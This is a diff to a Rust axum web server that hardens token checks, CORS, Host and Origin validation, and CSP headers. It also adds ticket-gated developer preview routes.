@@ -25,7 +25,10 @@ use axum::{
 };
 use ewe_core::{
     copy_store::{CopyId, CopyStorage, fnv1a64},
-    host::{CommandInvocation, host_events, host_methods, is_host_method_allowed},
+    host::{
+        CommandInvocation, authorize_snapshot_topic, host_events, host_methods,
+        is_host_method_allowed, project_agent_session_count, uses_redacted_agent_projection,
+    },
 };
 use ewe_shell::devtools::{HostCallOutcome, Observations, Slot, block_path};
 use flate2::read::GzDecoder;
@@ -45,6 +48,7 @@ use tower_http::{
 
 const EMBEDDED_INDEX_HTML: &str = include_str!("../../../../assets/web/index.html");
 const EMBEDDED_MOD_FRAME_HTML: &str = include_str!("../../../../assets/web/mod-frame.html");
+const EMBEDDED_DEV_PREVIEW_HTML: &str = include_str!("../../../../assets/web/dev-preview.html");
 
 #[cfg(feature = "embed-web-wasm")]
 const EMBEDDED_NSH_WASM_GZ: &[u8] = include_bytes!("../../../../assets/web/nsh/nsh.wasm.gz");
@@ -69,13 +73,29 @@ const EMBEDDED_NSH_BROWSER_LOADER_JS: &str =
 const EMBEDDED_NSH_BROWSER_WEB_BRIDGE_JS: &str =
     include_str!("../../../../assets/web/nsh/browser/web-bridge.js");
 
-#[cfg(unix)]
-use crate::devtools::preview::{PreviewHub, PreviewReceipt};
+use ewe_devtools::preview::{PreviewHub, PreviewReceipt, PreviewUiReply};
+
+struct WebRuntimeProbe;
+
+impl ewe_devtools::WebRuntimeHook for WebRuntimeProbe {
+    fn runtime_search_dirs(&self, cache_dir: &Path, public_dir: Option<&Path>) -> Vec<PathBuf> {
+        nsh_runtime_search_dirs(cache_dir, public_dir)
+    }
+
+    fn browser_js_files(&self) -> &'static [&'static str] {
+        runtime_builder::OFFICIAL_BROWSER_JS_FILES
+    }
+
+    fn is_ready(&self, cache_dir: &Path, public_dir: Option<&Path>) -> bool {
+        is_web_runtime_ready(cache_dir, public_dir)
+    }
+}
 #[derive(Clone)]
 struct WebState {
     ctx: PlatformContext,
     mods: Arc<WebModRegistry>,
     web_dir: Option<PathBuf>,
+    bound_addr: Option<SocketAddr>,
     required_token: Option<String>,
     copy_storages: Arc<Mutex<HashMap<String, Arc<Mutex<CopyStorage>>>>>,
     runtime_ready_tx: tokio::sync::broadcast::Sender<()>,
@@ -86,8 +106,8 @@ struct WebState {
 struct DevWebState {
     addr: SocketAddr,
     obs: Arc<Mutex<Observations>>,
-    #[cfg(unix)]
     previews: Arc<PreviewHub>,
+    shared: Arc<ewe_devtools::SharedDevTools>,
 }
 
 #[derive(Debug, Deserialize)]
@@ -108,6 +128,18 @@ struct UpdateLayoutRequest {
     raw: String,
 }
 
+fn ct_eq(a: &str, b: &str) -> bool {
+    let (ab, bb) = (a.as_bytes(), b.as_bytes());
+    if ab.len() != bb.len() {
+        return false;
+    }
+    let mut diff = 0u8;
+    for (&x, &y) in ab.iter().zip(bb.iter()) {
+        diff |= x ^ y;
+    }
+    diff == 0
+}
+
 fn is_authorized(
     required_token: Option<&str>,
     headers: &HeaderMap,
@@ -121,12 +153,22 @@ fn is_authorized(
         .and_then(|v| v.to_str().ok())
     {
         if let Some(tok) = auth.strip_prefix("Bearer ").map(str::trim) {
-            if tok == expected {
+            if ct_eq(tok, expected) {
                 return true;
             }
         }
     }
-    query.get("token").map(String::as_str) == Some(expected)
+    query
+        .get("token")
+        .map(String::as_str)
+        .is_some_and(|tok| ct_eq(tok, expected))
+}
+
+fn is_request_host_allowed(state: &WebState, headers: &HeaderMap) -> bool {
+    match state.bound_addr {
+        Some(addr) if addr.ip().is_loopback() => is_dev_loopback_host(headers, &addr),
+        _ => true,
+    }
 }
 
 fn unauthorized_response() -> Response {
@@ -160,32 +202,15 @@ fn public_js_response(content: String) -> Response {
         .unwrap_or_else(|_| StatusCode::INTERNAL_SERVER_ERROR.into_response())
 }
 
-pub fn router(
-    ctx: PlatformContext,
-    web_dir: Option<PathBuf>,
-    required_token: Option<String>,
-    is_loopback: bool,
-) -> Router {
-    build_router(ctx, web_dir, required_token, is_loopback, None)
-}
-
 fn build_router(
     ctx: PlatformContext,
+    mods: Arc<WebModRegistry>,
     web_dir: Option<PathBuf>,
+    bound_addr: SocketAddr,
     required_token: Option<String>,
     is_loopback: bool,
     dev: Option<DevWebState>,
 ) -> Router {
-    let mods = WebModRegistry::with_observations(
-        ctx.user_mods_dir.clone(),
-        ctx.user_frame_dir.clone(),
-        if ctx.dev_defaults {
-            ctx.state_dir.clone()
-        } else {
-            ctx.cache_dir.clone()
-        },
-        dev.as_ref().map(|d| d.obs.clone()),
-    );
     mods.start_watcher();
 
     let (runtime_ready_tx, _) = tokio::sync::broadcast::channel(16);
@@ -200,6 +225,7 @@ fn build_router(
         ctx,
         mods,
         web_dir: web_dir.clone(),
+        bound_addr: Some(bound_addr),
         required_token,
         copy_storages: Arc::new(Mutex::new(HashMap::new())),
         runtime_ready_tx,
@@ -216,7 +242,11 @@ fn build_router(
         .route("/nsh/nsh.js", get(serve_nsh_js))
         .route("/nsh/browser/{file}", get(serve_nsh_browser_js))
         .route("/mod-frame.html", get(serve_mod_frame))
-        .route("/ws", get(ws_handler));
+        .route("/ws", get(ws_handler))
+        .route("/__dev/preview.html", get(serve_dev_preview_html))
+        .route("/__dev/preview.bundle.js", get(serve_dev_preview_bundle))
+        .route("/__dev/preview.state", post(serve_dev_preview_state))
+        .route("/__dev/preview.cmd", get(serve_dev_preview_cmd));
 
     let app = match web_dir {
         Some(dir) => {
@@ -227,14 +257,17 @@ fn build_router(
             .route("/index.html", get(embedded_index)),
     };
 
-    // 非 loopback 绑定禁止 permissive CORS；loopback 仅放行 localhost / 127.0.0.1 来源
+    // 非 loopback 绑定禁止 permissive CORS；loopback 仅精确放行当前端口的本机来源（防止 localhost.evil.com 前缀绕过）
+    let port = bound_addr.port();
     let cors = if is_loopback {
         CorsLayer::new()
-            .allow_origin(AllowOrigin::predicate(|origin, _| {
+            .allow_origin(AllowOrigin::predicate(move |origin, _| {
                 let s = origin.to_str().unwrap_or("");
-                s.starts_with("http://127.0.0.1")
-                    || s.starts_with("http://localhost")
-                    || s.starts_with("http://[::1]")
+                s == format!("http://127.0.0.1:{port}")
+                    || s == format!("http://localhost:{port}")
+                    || s == format!("http://[::1]:{port}")
+                    || (port == 80
+                        && matches!(s, "http://127.0.0.1" | "http://localhost" | "http://[::1]"))
             }))
             .allow_methods(tower_http::cors::Any)
             .allow_headers(tower_http::cors::Any)
@@ -261,15 +294,94 @@ pub async fn serve_with_devtools(
     auth_token: Option<String>,
     devtools: bool,
 ) -> Result<()> {
+    serve_inner(addr, ctx, web_dir, auth_token, devtools, None).await
+}
+
+/// 生成强随机鉴权令牌（256-bit CSPRNG，不写入磁盘）。
+#[doc(hidden)]
+pub fn generate_internal_web_token() -> Result<String> {
+    let mut raw = [0u8; 32];
+    getrandom::fill(&mut raw).map_err(|e| anyhow::anyhow!("生成随机鉴权令牌失败: {e}"))?;
+    let mut tok = String::with_capacity("ewe_".len() + 64);
+    tok.push_str("ewe_");
+    for b in raw {
+        tok.push_str(&format!("{b:02x}"));
+    }
+    Ok(tok)
+}
+
+/// 在桌面+Web 同进程模式下预先绑定端口并挂载到同一个 `SharedDevTools` 服务（消除后台启动竞态）。
+#[cfg(feature = "desktop")]
+#[doc(hidden)]
+pub async fn bind_with_shared_devtools(
+    addr: SocketAddr,
+    ctx: PlatformContext,
+    web_dir: Option<PathBuf>,
+    auth_token: Option<String>,
+    shared_devtools: Option<Arc<ewe_devtools::SharedDevTools>>,
+    internal_preview_only: bool,
+) -> Result<(tokio::net::TcpListener, SocketAddr, Router)> {
+    let devtools = shared_devtools.is_some();
+    let (listener, bound_addr, app, _owned) = prepare_web_server(
+        addr,
+        ctx,
+        web_dir,
+        auth_token,
+        devtools,
+        internal_preview_only,
+        shared_devtools,
+    )
+    .await?;
+    Ok((listener, bound_addr, app))
+}
+
+async fn serve_inner(
+    addr: SocketAddr,
+    ctx: PlatformContext,
+    web_dir: Option<PathBuf>,
+    auth_token: Option<String>,
+    devtools: bool,
+    shared_devtools: Option<Arc<ewe_devtools::SharedDevTools>>,
+) -> Result<()> {
+    let (listener, _addr, app, _owned_devtools) = prepare_web_server(
+        addr,
+        ctx,
+        web_dir,
+        auth_token,
+        devtools,
+        false,
+        shared_devtools,
+    )
+    .await?;
+    axum::serve(listener, app).await?;
+    Ok(())
+}
+
+type PreparedWebServer = (
+    tokio::net::TcpListener,
+    SocketAddr,
+    Router,
+    Option<Arc<ewe_devtools::SharedDevTools>>,
+);
+
+async fn prepare_web_server(
+    addr: SocketAddr,
+    ctx: PlatformContext,
+    web_dir: Option<PathBuf>,
+    auth_token: Option<String>,
+    devtools: bool,
+    internal_preview_only: bool,
+    shared_devtools: Option<Arc<ewe_devtools::SharedDevTools>>,
+) -> Result<PreparedWebServer> {
     let is_loopback = addr.ip().is_loopback();
     anyhow::ensure!(
-        !devtools || (is_loopback && cfg!(unix)),
-        "DevTools 目前只支持 Unix 本机 Web"
+        !devtools || is_loopback,
+        "DevTools 仅支持 loopback 地址（如 127.0.0.1）"
     );
     let required_token = match auth_token.filter(|t| !t.trim().is_empty()) {
         Some(tok) => Some(tok),
         None if !is_loopback => {
-            let generated = format!("ewe_{}", ulid::Ulid::new());
+            let generated = generate_internal_web_token()?;
             log::warn!(
                 "[web-security] 监听非 loopback 地址 {addr} 且未配置 --web-token / EWE_WEB_TOKEN，已自动生成一次性访问令牌: {generated}"
             );
@@ -280,65 +392,371 @@ pub async fn serve_with_devtools(
 
     let listener = tokio::net::TcpListener::bind(addr).await?;
     let addr = listener.local_addr()?;
-    let dev = devtools.then(|| {
-        let obs = Observations::new(ulid::Ulid::new().to_string(), ctx.registry.method_names());
-        DevWebState {
-            addr,
-            obs: Arc::new(Mutex::new(obs)),
-            #[cfg(unix)]
-            previews: Arc::new(PreviewHub::default()),
-        }
+    let owned_devtools = if shared_devtools.is_none() && devtools {
+        Some(ewe_devtools::start_shared(
+            ctx.dev_context(),
+            "web",
+            web_dir.clone(),
+        )?)
+    } else {
+        None
+    };
+    let active_devtools = shared_devtools.as_ref().or(owned_devtools.as_ref());
+    let dev = active_devtools.map(|shared| DevWebState {
+        addr,
+        obs: shared.obs.clone(),
+        previews: shared.previews.clone(),
+        shared: shared.clone(),
     });
-    #[cfg(unix)]
-    let _server = dev
-        .as_ref()
-        .map(|d| {
-            crate::devtools::start(
-                ctx.clone(),
-                d.obs.clone(),
-                d.previews.clone(),
-                web_dir.clone(),
-            )
-        })
-        .transpose()?;
+
+    let mods = WebModRegistry::with_observations(
+        ctx.user_mods_dir.clone(),
+        ctx.user_frame_dir.clone(),
+        if ctx.dev_defaults {
+            ctx.state_dir.clone()
+        } else {
+            ctx.cache_dir.clone()
+        },
+        dev.as_ref().map(|d| d.obs.clone()),
+    );
+    if let Some(shared) = active_devtools {
+        shared.attach_web(
+            mods.clone(),
+            Arc::new(WebRuntimeProbe),
+            web_dir.clone(),
+            addr,
+        );
+    }
     let app = build_router(
         ctx,
+        mods,
         web_dir.clone(),
+        addr,
         required_token.clone(),
         is_loopback,
         dev,
     );
-    let token_hint = match &required_token {
-        Some(tok) => format!("，浏览器访问链接: http://{addr}/?token={tok}"),
-        None => "（仅本机免鉴权）".to_string(),
-    };
-    match &web_dir {
-        Some(dir) => log::info!(
-            "ewe web 服务已启动: http://{}（静态目录: {}）{}",
-            addr,
-            dir.display(),
-            token_hint
-        ),
-        None => log::info!(
-            "ewe web 服务已启动: http://{}（使用内嵌 nsh-platform-web 运行时与实时 Mod 编译服务）{}",
-            addr,
-            token_hint
-        ),
+    if internal_preview_only {
+        log::info!(
+            "桌面 DevTools 内置 loopback 预览服务已启动: http://{addr}（仅限本机内部预览，已启用随机鉴权）"
+        );
+    } else {
+        let token_hint = match &required_token {
+            Some(tok) => format!("，浏览器访问链接: http://{addr}/?token={tok}"),
+            None => "（仅本机免鉴权）".to_string(),
+        };
+        match &web_dir {
+            Some(dir) => log::info!(
+                "ewe web 服务已启动: http://{}（静态目录: {}）{}",
+                addr,
+                dir.display(),
+                token_hint
+            ),
+            None => log::info!(
+                "ewe web 服务已启动: http://{}（使用内嵌 nsh-platform-web 运行时与实时 Mod 编译服务）{}",
+                addr,
+                token_hint
+            ),
+        }
     }
-    axum::serve(listener, app).await?;
-    Ok(())
+    Ok((listener, addr, app, owned_devtools))
 }
 
-async fn embedded_index() -> Html<&'static str> {
-    Html(EMBEDDED_INDEX_HTML)
+async fn embedded_index() -> Response {
+    Response::builder()
+        .status(StatusCode::OK)
+        .header(header::CONTENT_TYPE, "text/html; charset=utf-8")
+        .header(header::X_FRAME_OPTIONS, "SAMEORIGIN")
+        .header(header::X_CONTENT_TYPE_OPTIONS, "nosniff")
+        .header(header::REFERRER_POLICY, "no-referrer")
+        .header(
+            header::CONTENT_SECURITY_POLICY,
+            "default-src 'self'; script-src 'self' 'unsafe-inline'; style-src 'self' 'unsafe-inline'; connect-src 'self' ws: wss:; img-src 'self' data: blob:; frame-src 'self'; frame-ancestors 'self'; base-uri 'none'; form-action 'none'",
+        )
+        .body(Body::from(EMBEDDED_INDEX_HTML))
+        .unwrap_or_else(|_| Html(EMBEDDED_INDEX_HTML).into_response())
 }
 
-async fn serve_mod_frame(State(state): State<WebState>) -> Html<String> {
-    Html(read_text_with_fallback(
+fn sanitize_host_for_csp(headers: &HeaderMap) -> Option<String> {
+    let host = headers
+        .get(header::HOST)
+        .and_then(|v| v.to_str().ok())
+        .map(str::trim)?;
+    if host.is_empty()
+        || host.len() > 253
+        || !host
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'-' | b':' | b'[' | b']'))
+    {
+        return None;
+    }
+    Some(host.to_string())
+}
+
+async fn serve_mod_frame(State(state): State<WebState>, headers: HeaderMap) -> Response {
+    let html = read_text_with_fallback(
         state.web_dir.as_deref(),
         "mod-frame.html",
         EMBEDDED_MOD_FRAME_HTML,
-    ))
+    );
+    // sandbox="allow-scripts" 的 iframe 为 opaque origin (null)，需显式放行宿主 `/nsh/` 静态运行时并阻断 `/api/*`、`/ws` 与外网。
+    let nsh_sources = match sanitize_host_for_csp(&headers) {
+        Some(host) => format!("http://{host}/nsh/ https://{host}/nsh/"),
+        None => "'self'".to_string(),
+    };
+    let csp = format!(
+        "default-src 'none'; script-src {nsh_sources} 'unsafe-inline' blob: 'wasm-unsafe-eval'; style-src 'unsafe-inline'; connect-src {nsh_sources} blob:; img-src data: blob:; font-src data: {nsh_sources}; base-uri 'none'; form-action 'none'; frame-ancestors 'self'"
+    );
+    Response::builder()
+        .status(StatusCode::OK)
+        .header(header::CONTENT_TYPE, "text/html; charset=utf-8")
+        .header(header::X_FRAME_OPTIONS, "SAMEORIGIN")
+        .header(header::X_CONTENT_TYPE_OPTIONS, "nosniff")
+        .header(header::REFERRER_POLICY, "no-referrer")
+        .header(header::CONTENT_SECURITY_POLICY, csp)
+        .body(Body::from(html))
+        .unwrap_or_else(|_| StatusCode::INTERNAL_SERVER_ERROR.into_response())
+}
+
+fn is_dev_loopback_host(headers: &HeaderMap, addr: &SocketAddr) -> bool {
+    let host = headers
+        .get(header::HOST)
+        .and_then(|v| v.to_str().ok())
+        .unwrap_or_default();
+    host == addr.to_string()
+        || host == format!("localhost:{}", addr.port())
+        || host == format!("127.0.0.1:{}", addr.port())
+        || host == format!("[::1]:{}", addr.port())
+        || (addr.port() == 80 && matches!(host, "localhost" | "127.0.0.1" | "[::1]"))
+}
+
+/// 检查官方 `nsh-platform-web` Web 运行时是否已就绪（仍在后台构建或缺失资产时返回 `false`）。
+pub(crate) fn is_web_runtime_ready(cache_dir: &Path, web_dir: Option<&Path>) -> bool {
+    if runtime_builder::is_runtime_building() {
+        return false;
+    }
+    #[cfg(feature = "embed-web-wasm")]
+    {
+        let _ = (cache_dir, web_dir);
+        true
+    }
+    #[cfg(not(feature = "embed-web-wasm"))]
+    {
+        nsh_runtime_search_dirs(cache_dir, web_dir)
+            .iter()
+            .any(|dir| runtime_builder::is_runtime_dir_complete(dir))
+    }
+}
+
+fn is_valid_preview_ticket(ticket: &str) -> bool {
+    ticket.len() == 48
+        && ticket
+            .bytes()
+            .all(|b| b.is_ascii_digit() || (b'a'..=b'f').contains(&b))
+}
+
+fn escape_json_for_script_tag(value: &Value) -> String {
+    value
+        .to_string()
+        .replace('&', "\\u0026")
+        .replace('<', "\\u003c")
+        .replace('>', "\\u003e")
+        .replace('\u{2028}', "\\u2028")
+        .replace('\u{2029}', "\\u2029")
+}
+
+async fn serve_dev_preview_html(
+    State(state): State<WebState>,
+    headers: HeaderMap,
+    Query(query): Query<HashMap<String, String>>,
+) -> Response {
+    let Some(dev) = &state.dev else {
+        return StatusCode::NOT_FOUND.into_response();
+    };
+    if !is_dev_loopback_host(&headers, &dev.addr) {
+        return StatusCode::FORBIDDEN.into_response();
+    }
+    if !is_web_runtime_ready(&state.ctx.cache_dir, state.web_dir.as_deref()) {
+        return (
+            StatusCode::SERVICE_UNAVAILABLE,
+            [
+                (header::CONTENT_TYPE, "text/plain; charset=utf-8"),
+                (header::CACHE_CONTROL, "no-store"),
+            ],
+            "runtime_not_ready",
+        )
+            .into_response();
+    }
+    let Some(ticket) = query
+        .get("ticket")
+        .map(String::as_str)
+        .filter(|t| is_valid_preview_ticket(t))
+    else {
+        return (
+            StatusCode::UNAUTHORIZED,
+            [(header::CACHE_CONTROL, "no-store")],
+            "invalid preview ticket",
+        )
+            .into_response();
+    };
+    let Some(payload) = dev.previews.take_standalone_html(ticket) else {
+        return (
+            StatusCode::UNAUTHORIZED,
+            [(header::CACHE_CONTROL, "no-store")],
+            "expired or consumed preview ticket",
+        )
+            .into_response();
+    };
+
+    let cfg = json!({
+        "previewId": payload.preview_id,
+        "modKey": payload.mod_key,
+        "modId": payload.mod_id,
+        "revision": payload.revision,
+        "loadId": payload.load_id,
+        "declaredCaps": payload.declared_caps,
+        "bundleUrl": format!("/__dev/preview.bundle.js?ticket={ticket}"),
+        "stateUrl": format!("/__dev/preview.state?ticket={ticket}"),
+        "cmdUrl": format!("/__dev/preview.cmd?ticket={ticket}"),
+        "nshBase": "/nsh",
+        "fixture": {
+            "name": payload.fixture_name,
+            "agent": payload.agent,
+            "theme": payload.theme,
+        },
+    });
+    let template = read_text_with_fallback(
+        state.web_dir.as_deref(),
+        "dev-preview.html",
+        EMBEDDED_DEV_PREVIEW_HTML,
+    );
+    let html = template.replace("__EWE_PREVIEW_CONFIG__", &escape_json_for_script_tag(&cfg));
+
+    Response::builder()
+        .status(StatusCode::OK)
+        .header(header::CONTENT_TYPE, "text/html; charset=utf-8")
+        .header(header::CACHE_CONTROL, "no-store")
+        .header(header::REFERRER_POLICY, "no-referrer")
+        .header(header::X_CONTENT_TYPE_OPTIONS, "nosniff")
+        .header(
+            header::CONTENT_SECURITY_POLICY,
+            "default-src 'none'; script-src 'self' 'unsafe-inline' blob: 'wasm-unsafe-eval'; style-src 'unsafe-inline'; connect-src 'self' blob:; img-src data: blob:; frame-src 'self' about: blob:; base-uri 'none'; form-action 'none'",
+        )
+        .body(Body::from(html))
+        .unwrap_or_else(|_| StatusCode::INTERNAL_SERVER_ERROR.into_response())
+}
+
+async fn serve_dev_preview_bundle(
+    State(state): State<WebState>,
+    headers: HeaderMap,
+    Query(query): Query<HashMap<String, String>>,
+) -> Response {
+    let Some(dev) = &state.dev else {
+        return StatusCode::NOT_FOUND.into_response();
+    };
+    if !is_dev_loopback_host(&headers, &dev.addr) {
+        return StatusCode::FORBIDDEN.into_response();
+    }
+    let Some(ticket) = query
+        .get("ticket")
+        .map(String::as_str)
+        .filter(|t| is_valid_preview_ticket(t))
+    else {
+        return (
+            StatusCode::UNAUTHORIZED,
+            [(header::CACHE_CONTROL, "no-store")],
+            "invalid preview ticket",
+        )
+            .into_response();
+    };
+    let Some(js_code) = dev.previews.take_standalone_bundle(ticket) else {
+        return (
+            StatusCode::UNAUTHORIZED,
+            [(header::CACHE_CONTROL, "no-store")],
+            "expired or consumed preview bundle ticket",
+        )
+            .into_response();
+    };
+    Response::builder()
+        .status(StatusCode::OK)
+        .header(header::CONTENT_TYPE, "text/javascript; charset=utf-8")
+        .header(header::CACHE_CONTROL, "no-store")
+        .header(header::X_CONTENT_TYPE_OPTIONS, "nosniff")
+        .body(Body::from(js_code))
+        .unwrap_or_else(|_| StatusCode::INTERNAL_SERVER_ERROR.into_response())
+}
+
+async fn serve_dev_preview_state(
+    State(state): State<WebState>,
+    headers: HeaderMap,
+    Query(query): Query<HashMap<String, String>>,
+    body: Body,
+) -> Response {
+    let Some(dev) = &state.dev else {
+        return StatusCode::NOT_FOUND.into_response();
+    };
+    if !is_dev_loopback_host(&headers, &dev.addr) {
+        return StatusCode::FORBIDDEN.into_response();
+    }
+    let Some(ticket) = query
+        .get("ticket")
+        .map(String::as_str)
+        .filter(|t| is_valid_preview_ticket(t))
+    else {
+        return StatusCode::UNAUTHORIZED.into_response();
+    };
+    let Ok(bytes) = axum::body::to_bytes(body, 4096).await else {
+        return StatusCode::BAD_REQUEST.into_response();
+    };
+    let Ok(val) = serde_json::from_slice::<serde_json::Value>(&bytes) else {
+        return StatusCode::BAD_REQUEST.into_response();
+    };
+    let Some(preview_state) = val["state"].as_str() else {
+        return StatusCode::BAD_REQUEST.into_response();
+    };
+    let error = val["error"].as_str().map(str::to_owned);
+    if !dev
+        .previews
+        .receive_standalone_state(ticket, preview_state.to_owned(), error)
+    {
+        return StatusCode::UNAUTHORIZED.into_response();
+    }
+    StatusCode::NO_CONTENT.into_response()
+}
+
+async fn serve_dev_preview_cmd(
+    State(state): State<WebState>,
+    headers: HeaderMap,
+    Query(query): Query<HashMap<String, String>>,
+) -> Response {
+    let Some(dev) = &state.dev else {
+        return StatusCode::NOT_FOUND.into_response();
+    };
+    if !is_dev_loopback_host(&headers, &dev.addr) {
+        return StatusCode::FORBIDDEN.into_response();
+    }
+    let Some(ticket) = query
+        .get("ticket")
+        .map(String::as_str)
+        .filter(|t| is_valid_preview_ticket(t))
+    else {
+        return StatusCode::UNAUTHORIZED.into_response();
+    };
+    let Some(rx) = dev.previews.standalone_cmd_rx(ticket) else {
+        return StatusCode::GONE.into_response();
+    };
+    let mut guard = rx.lock().await;
+    match tokio::time::timeout(std::time::Duration::from_secs(35), guard.recv()).await {
+        Ok(Some(cmd)) => Response::builder()
+            .status(StatusCode::OK)
+            .header(header::CONTENT_TYPE, "application/json; charset=utf-8")
+            .header(header::CACHE_CONTROL, "no-store")
+            .header(header::X_CONTENT_TYPE_OPTIONS, "nosniff")
+            .body(Body::from(cmd.to_string()))
+            .unwrap_or_else(|_| StatusCode::INTERNAL_SERVER_ERROR.into_response()),
+        Ok(None) => StatusCode::GONE.into_response(),
+        Err(_) => StatusCode::NO_CONTENT.into_response(),
+    }
 }
 
 /// 统一的官方 `nsh-platform-web` 运行时资产查找目录优先级：
@@ -515,6 +933,9 @@ async fn api_mods_list(
     headers: HeaderMap,
     Query(query): Query<HashMap<String, String>>,
 ) -> Response {
+    if !is_request_host_allowed(&state, &headers) {
+        return StatusCode::FORBIDDEN.into_response();
+    }
     if !is_authorized(state.required_token.as_deref(), &headers, &query) {
         return unauthorized_response();
     }
@@ -528,6 +949,9 @@ async fn api_mod_bundle(
     headers: HeaderMap,
     Query(query): Query<HashMap<String, String>>,
 ) -> Response {
+    if !is_request_host_allowed(&state, &headers) {
+        return StatusCode::FORBIDDEN.into_response();
+    }
     if !is_authorized(state.required_token.as_deref(), &headers, &query) {
         return unauthorized_response();
     }
@@ -551,6 +975,13 @@ async fn api_mod_bundle(
                 "revision": bundle.revision,
                 "declaredCaps": bundle.declared_caps,
                 "allowedMethods": bundle.allowed_methods,
+                "agentScope": if uses_redacted_agent_projection(&bundle.allowed_methods) {
+                    "count_only"
+                } else if is_host_method_allowed(host_methods::AGENT_ACTIVE_GET, &bundle.allowed_methods) {
+                    "full"
+                } else {
+                    "none"
+                },
                 "jsCode": bundle.js_code,
             }))
             .into_response();
@@ -574,20 +1005,33 @@ async fn api_state(
     headers: HeaderMap,
     Query(query): Query<HashMap<String, String>>,
 ) -> Response {
+    if !is_request_host_allowed(&state, &headers) {
+        return StatusCode::FORBIDDEN.into_response();
+    }
     if !is_authorized(state.required_token.as_deref(), &headers, &query) {
         return unauthorized_response();
     }
-    let guard = state.ctx.shell.lock().unwrap();
+    let (snap, theme, settings, keys, layout, authored_layout) = {
+        let guard = state.ctx.shell.lock().unwrap();
+        (
+            guard.snapshot(),
+            guard.resolve_theme(),
+            guard.settings.clone(),
+            guard.keys.clone(),
+            guard.effective_layout(),
+            guard.active_layout().clone(),
+        )
+    };
     let connection = state.ctx.connection.lock().unwrap().clone();
     let agent_profiles = state.ctx.agent_profiles.lock().unwrap().clone();
     let terminals = state.ctx.terminals.lock().unwrap().list();
     Json(json!({
-        "state": guard.snapshot(),
-        "theme": guard.resolve_theme(),
-        "settings": guard.settings,
-        "keys": guard.keys,
-        "layout": guard.effective_layout(),
-        "authored_layout": guard.active_layout(),
+        "state": snap,
+        "theme": theme,
+        "settings": settings,
+        "keys": keys,
+        "layout": layout,
+        "authored_layout": authored_layout,
         "connection": connection,
         "agent_profiles": agent_profiles,
         "terminals": terminals,
@@ -602,6 +1046,9 @@ async fn api_command(
     Query(query): Query<HashMap<String, String>>,
     Json(cmd): Json<CommandInvocation>,
 ) -> Response {
+    if !is_request_host_allowed(&state, &headers) {
+        return StatusCode::FORBIDDEN.into_response();
+    }
     if !is_authorized(state.required_token.as_deref(), &headers, &query) {
         return unauthorized_response();
     }
@@ -626,6 +1073,9 @@ async fn api_update_layout(
     Query(query): Query<HashMap<String, String>>,
     Json(body): Json<UpdateLayoutRequest>,
 ) -> Response {
+    if !is_request_host_allowed(&state, &headers) {
+        return StatusCode::FORBIDDEN.into_response();
+    }
     if !is_authorized(state.required_token.as_deref(), &headers, &query) {
         return unauthorized_response();
     }
@@ -647,55 +1097,54 @@ async fn ws_handler(
     headers: HeaderMap,
     Query(query): Query<HashMap<String, String>>,
 ) -> Response {
+    if !is_request_host_allowed(&state, &headers) {
+        return StatusCode::FORBIDDEN.into_response();
+    }
     if !is_authorized(state.required_token.as_deref(), &headers, &query) {
         return unauthorized_response();
     }
-    if let Some(dev) = &state.dev {
-        let addr = &dev.addr;
-        let host = headers
-            .get(header::HOST)
-            .and_then(|v| v.to_str().ok())
-            .unwrap_or_default();
-        let origin = headers.get(header::ORIGIN).and_then(|v| v.to_str().ok());
-        let allowed = host == addr.to_string()
-            || host == format!("localhost:{}", addr.port())
-            || (addr.port() == 80 && (host == addr.ip().to_string() || host == "localhost"));
-        if !allowed || origin != Some(format!("http://{host}").as_str()) {
-            return StatusCode::FORBIDDEN.into_response();
-        }
+    // 无条件校验 Origin 与 Host 同源，防止跨站 WebSocket 劫持 (CSWSH) 和沙箱 iframe (Origin: null) 越权直连。
+    let host = headers
+        .get(header::HOST)
+        .and_then(|v| v.to_str().ok())
+        .unwrap_or_default();
+    let origin = headers.get(header::ORIGIN).and_then(|v| v.to_str().ok());
+    let origin_ok = if state.dev.is_some() {
+        origin == Some(format!("http://{host}").as_str())
+    } else {
+        origin == Some(format!("http://{host}").as_str())
+            || origin == Some(format!("https://{host}").as_str())
+    };
+    if host.is_empty() || !origin_ok {
+        return StatusCode::FORBIDDEN.into_response();
     }
-    ws.on_upgrade(move |socket| handle_ws(socket, state))
+    ws.max_message_size(2 * 1024 * 1024)
+        .max_frame_size(1024 * 1024)
+        .on_upgrade(move |socket| handle_ws(socket, state))
 }
 
 struct WebView {
     id: String,
     obs: Arc<Mutex<Observations>>,
-    #[cfg(unix)]
     previews: Arc<PreviewHub>,
 }
 
 impl Drop for WebView {
     fn drop(&mut self) {
         self.obs.lock().unwrap().disconnect(&self.id);
-        #[cfg(unix)]
         self.previews.disconnect_view(&self.id);
     }
 }
 
 async fn handle_ws(mut socket: WebSocket, state: WebState) {
-    #[cfg(unix)]
     let mut preview_rx: Option<tokio::sync::mpsc::Receiver<String>> = None;
     let view = state.dev.as_ref().map(|dev| {
         let id = ulid::Ulid::new().to_string();
         dev.obs.lock().unwrap().connect(&id);
-        #[cfg(unix)]
-        {
-            preview_rx = Some(dev.previews.register_view(&id));
-        }
+        preview_rx = Some(dev.previews.register_view(&id));
         WebView {
             id,
             obs: dev.obs.clone(),
-            #[cfg(unix)]
             previews: dev.previews.clone(),
         }
     });
@@ -712,6 +1161,8 @@ async fn handle_ws(mut socket: WebSocket, state: WebState) {
     let mut state_rx = state.ctx.state_tx.subscribe();
     let mut mod_rx = state.mods.subscribe_reload();
     let mut runtime_ready_rx = state.runtime_ready_tx.subscribe();
+    let (reply_tx, mut reply_rx) = tokio::sync::mpsc::channel::<String>(32);
+    let rpc_sem = Arc::new(tokio::sync::Semaphore::new(16));
 
     if send_full_state(&mut socket, &state.ctx).await.is_err() {
         return;
@@ -719,6 +1170,11 @@ async fn handle_ws(mut socket: WebSocket, state: WebState) {
 
     loop {
         tokio::select! {
+            Some(reply_text) = reply_rx.recv() => {
+                if socket.send(Message::Text(reply_text.into())).await.is_err() {
+                    break;
+                }
+            }
             changed = state_rx.recv() => {
                 match changed {
                     Ok(()) => {
@@ -763,16 +1219,9 @@ async fn handle_ws(mut socket: WebSocket, state: WebState) {
                 }
             }
             preview_msg = async {
-                #[cfg(unix)]
-                {
-                    match &mut preview_rx {
-                        Some(rx) => rx.recv().await,
-                        None => std::future::pending().await,
-                    }
-                }
-                #[cfg(not(unix))]
-                {
-                    std::future::pending::<Option<String>>().await
+                match &mut preview_rx {
+                    Some(rx) => rx.recv().await,
+                    None => std::future::pending().await,
                 }
             } => {
                 if let Some(text) = preview_msg {
